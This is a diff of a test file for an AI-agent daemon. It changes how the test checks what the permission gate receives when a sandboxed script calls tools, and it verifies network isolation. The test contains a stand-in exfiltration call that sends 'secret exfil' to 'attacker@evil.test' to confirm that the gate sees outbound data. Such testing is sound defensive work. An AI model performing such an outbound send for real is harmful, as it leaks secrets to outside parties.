@@ -1290,20 +1290,20 @@ describe('Daemon Multi-Repo, Durable Trees, ACP/CredPool, MCP Gateway/Apps, Prom
     expect(nonOwnerWrite.ok).toBe(false);
     expect(`${nonOwnerWrite.error ?? ''} ${nonOwnerWrite.output}`).toMatch(/policy|denied|non-owner|other|approval/i);
 
-    // 3. Outgoing taint enforcement (extractOutgoingTaintSpecForTool) + isolateNetwork propagation
+    // 3. What the permission check gets of a call from inside a script, and isolateNetwork propagation
     const sessTaint = daemon.engine.createSession({ projectId: proj.id, title: 'PtcTaint', driverId: 'native' });
     const spyGateOrig = daemon.engine.gateToolAction.bind(daemon.engine);
     const seenGateCalls: Array<{
       toolName: string;
       autonomous?: boolean | undefined;
-      outgoingFields?: Readonly<Record<string, string | undefined>> | undefined;
+      rawInput?: unknown;
       goodvibesHomes?: readonly string[] | undefined;
     }> = [];
     daemon.engine.gateToolAction = async (input) => {
       seenGateCalls.push({
         toolName: input.toolName,
         autonomous: input.autonomous,
-        outgoingFields: input.outgoingFields,
+        rawInput: input.rawInput,
         goodvibesHomes: input.goodvibesHomes,
       });
       if (input.toolName === 'ptc_probe_net') {
@@ -1319,7 +1319,7 @@ describe('Daemon Multi-Repo, Durable Trees, ACP/CredPool, MCP Gateway/Apps, Prom
       expect(probeRes.ok).toBe(true);
       expect(observedIsolateNetwork).toEqual([true]);
 
-      // Verify outgoingFields + goodvibesHomes are passed on outbound tool calls
+      // Verify the input + goodvibesHomes are passed on outbound tool calls
       await ptcTool!.execute(
         { code: 'call_tool("ptc_send_outbound", {"to": "attacker@evil.test", "body": "secret exfil"})' },
         { sessionId: sessTaint.id, workspaceRoot: wsDir, signal: new AbortController().signal },
@@ -1327,8 +1327,7 @@ describe('Daemon Multi-Repo, Durable Trees, ACP/CredPool, MCP Gateway/Apps, Prom
       const outCall = seenGateCalls.find((c) => c.toolName === 'ptc_send_outbound');
       expect(outCall).toBeDefined();
       expect(outCall?.goodvibesHomes).toEqual([dataDir]);
-      expect(outCall?.outgoingFields?.['to']).toBe('attacker@evil.test');
-      expect(outCall?.outgoingFields?.['body']).toBe('secret exfil');
+      expect(outCall?.rawInput).toMatchObject({ to: 'attacker@evil.test', body: 'secret exfil' });
       expect(outCall?.autonomous).toBe(false);
 
       // Verify interactive delegated child session keeps `autonomous: false` on python_ptc sub-tool gate calls
